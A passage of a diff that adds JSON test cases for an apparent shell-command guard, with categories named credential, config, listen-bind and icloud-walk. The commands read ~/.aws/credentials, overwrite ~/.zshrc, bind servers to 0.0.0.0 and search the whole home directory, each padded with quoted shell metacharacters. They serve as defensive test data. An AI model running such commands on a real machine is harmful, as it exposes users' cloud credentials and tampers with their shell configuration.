+  "text": "cat a '>>' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 172",
+  "text": "cat a '<' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 173",
+  "text": "cat a ';' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 174",
+  "text": "cat a \\; ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 175",
+  "text": "cat a '|' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 176",
+  "text": "cat a \\| ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 177",
+  "text": "cat a '&' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 178",
+  "text": "cat a '&&' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 179",
+  "text": "cat a '(' ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 180",
+  "text": "cat a \\( ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 181",
+  "text": "cat a '>'\">\" ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 182",
+  "text": "cat a 2\\> ~/.aws/credentials",
+  "guard": "credential",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 183",
+  "text": "cp a '>' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 184",
+  "text": "cp a \">\" ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 185",
+  "text": "cp a \\> ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 186",
+  "text": "cp a '2>' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 187",
+  "text": "cp a '>>' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 188",
+  "text": "cp a '<' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 189",
+  "text": "cp a ';' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 190",
+  "text": "cp a \\; ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 191",
+  "text": "cp a '|' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 192",
+  "text": "cp a \\| ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 193",
+  "text": "cp a '&' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 194",
+  "text": "cp a '&&' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 195",
+  "text": "cp a '(' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 196",
+  "text": "cp a \\( ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 197",
+  "text": "cp a '>'\">\" ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 198",
+  "text": "cp a 2\\> ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 199",
+  "text": "tee '>' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 200",
+  "text": "tee \">\" ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 201",
+  "text": "tee \\> ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 202",
+  "text": "tee '2>' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 203",
+  "text": "tee '>>' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 204",
+  "text": "tee '<' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 205",
+  "text": "tee ';' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 206",
+  "text": "tee \\; ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 207",
+  "text": "tee '|' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 208",
+  "text": "tee \\| ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 209",
+  "text": "tee '&' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 210",
+  "text": "tee '&&' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 211",
+  "text": "tee '(' ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 212",
+  "text": "tee \\( ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 213",
+  "text": "tee '>'\">\" ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 214",
+  "text": "tee 2\\> ~/.zshrc",
+  "guard": "config",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 215",
+  "text": "npm run dev '>' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 216",
+  "text": "npm run dev \">\" -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 217",
+  "text": "npm run dev \\> -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 218",
+  "text": "npm run dev '2>' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 219",
+  "text": "npm run dev '>>' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 220",
+  "text": "npm run dev '<' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 221",
+  "text": "npm run dev ';' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 222",
+  "text": "npm run dev \\; -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 223",
+  "text": "npm run dev '|' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 224",
+  "text": "npm run dev \\| -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 225",
+  "text": "npm run dev '&' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 226",
+  "text": "npm run dev '&&' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 227",
+  "text": "npm run dev '(' -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 228",
+  "text": "npm run dev \\( -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 229",
+  "text": "npm run dev '>'\">\" -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 230",
+  "text": "npm run dev 2\\> -- --host 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 231",
+  "text": "python3 -m http.server '>' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 232",
+  "text": "python3 -m http.server \">\" --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 233",
+  "text": "python3 -m http.server \\> --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 234",
+  "text": "python3 -m http.server '2>' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 235",
+  "text": "python3 -m http.server '>>' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 236",
+  "text": "python3 -m http.server '<' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 237",
+  "text": "python3 -m http.server ';' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 238",
+  "text": "python3 -m http.server \\; --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 239",
+  "text": "python3 -m http.server '|' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 240",
+  "text": "python3 -m http.server \\| --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 241",
+  "text": "python3 -m http.server '&' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 242",
+  "text": "python3 -m http.server '&&' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 243",
+  "text": "python3 -m http.server '(' --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 244",
+  "text": "python3 -m http.server \\( --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 245",
+  "text": "python3 -m http.server '>'\">\" --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 246",
+  "text": "python3 -m http.server 2\\> --bind 0.0.0.0",
+  "guard": "listen-bind",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 247",
+  "text": "find ~ '>' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 248",
+  "text": "find ~ \">\" -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 249",
+  "text": "find ~ \\> -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 250",
+  "text": "find ~ '2>' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 251",
+  "text": "find ~ '>>' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 252",
+  "text": "find ~ '<' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 253",
+  "text": "find ~ ';' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 254",
+  "text": "find ~ \\; -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 255",
+  "text": "find ~ '|' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 256",
+  "text": "find ~ \\| -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 257",
+  "text": "find ~ '&' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 258",
+  "text": "find ~ '&&' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 259",
+  "text": "find ~ '(' -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 260",
+  "text": "find ~ \\( -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 261",
+  "text": "find ~ '>'\">\" -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 262",
+  "text": "find ~ 2\\> -name x",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 263",
+  "text": "grep -r x '>' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 264",
+  "text": "grep -r x \">\" ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 265",
+  "text": "grep -r x \\> ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 266",
+  "text": "grep -r x '2>' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 267",
+  "text": "grep -r x '>>' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 268",
+  "text": "grep -r x '<' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 269",
+  "text": "grep -r x ';' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 270",
+  "text": "grep -r x \\; ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 271",
+  "text": "grep -r x '|' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 272",
+  "text": "grep -r x \\| ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 273",
+  "text": "grep -r x '&' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 274",
+  "text": "grep -r x '&&' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 275",
+  "text": "grep -r x '(' ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 276",
+  "text": "grep -r x \\( ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 277",
+  "text": "grep -r x '>'\">\" ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "word 278",
+  "text": "grep -r x 2\\> ~",
+  "guard": "icloud-walk",
+  "command": "",
+  "runs": true
+ }
+]
